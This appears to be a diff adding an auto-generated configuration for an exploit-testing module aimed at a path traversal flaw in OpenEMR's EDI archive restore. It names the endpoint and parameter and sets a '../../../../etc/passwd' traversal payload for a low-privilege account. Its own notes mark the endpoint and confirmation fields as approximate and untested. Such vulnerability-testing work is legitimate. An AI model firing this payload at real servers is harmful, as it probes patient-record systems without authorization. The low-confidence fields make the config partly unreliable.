@@ -1,0 +1,54 @@
+{
+  "cve": "CVE-2026-76614",
+  "module_type": "auxiliary",
+  "name": "OpenEMR < 8.3.0 Path Traversal (CVE-2026-76614)",
+  "description": "OpenEMR before 8.3.0 contains a path traversal vulnerability in the EDI archive restore function. The archrestore_sel POST parameter is passed to the archive restore handler without sanitization for path traversal sequences. The handler checks whether the supplied path exists on the filesystem, and the differing response messages leak whether the target path exists. An authenticated user with EOB Data Entry permissions can probe arbitrary filesystem paths on the server to determine file existence.",
+  "author": "AMENDER / Rezwanul Haque",
+  "disclosure_date": "19-08-26",
+  "poc_source": "synth-from-scratch",
+  "poc_url": "https://github.com/openemr/openemr/commit/7973cab3fe3f2fd2374ed71c02605e3c93491c36",
+  "references": [
+    [
+      "CVE",
+      "2026-76614"
+    ],
+    [
+      "CWE",
+      "22"
+    ],
+    [
+      "URL",
+      "https://github.com/openemr/openemr/security/advisories/GHSA-gfwc-jg5p-jcp4"
+    ],
+    [
+      "URL",
+      "https://github.com/openemr/openemr/commit/7973cab3fe3f2fd2374ed71c02605e3c93491c36"
+    ]
+  ],
+  "vuln_class": "path_traversal",
+  "vuln_endpoint": "/interface/billing/sl_eob_search.php",
+  "vuln_method": "POST",
+  "vuln_params": {
+    "archrestore_sel": "../../../../etc/passwd"
+  },
+  "confirm_pattern": "",
+  "fail_markers": [
+    "Not authorized",
+    "Access denied",
+    "login_screen.php",
+    "unauthorized",
+    "You are not authorized"
+  ],
+  "identity": "lowpriv",
+  "default_username": "lowpriv",
+  "default_site": "default",
+  "default_filepath": "",
+  "synthesized": true,
+  "poc_path": "data/pocs/synth_cve_2026_76614.py",
+  "_affected": "< 8.3.0",
+  "_low_confidence_fields": [
+    "endpoint",
+    "confirm"
+  ],
+  "_notes": "AUTO-BUILT config (Wave-2 prep, not yet run). Path traversal (file-existence oracle) in EDI archive restore archrestore_sel; differing messages leak path existence. Needs EOB Data Entry. Endpoint path approximate. | poc=synth-from-scratch | LOW-CONFIDENCE: endpoint, confirm"
+}
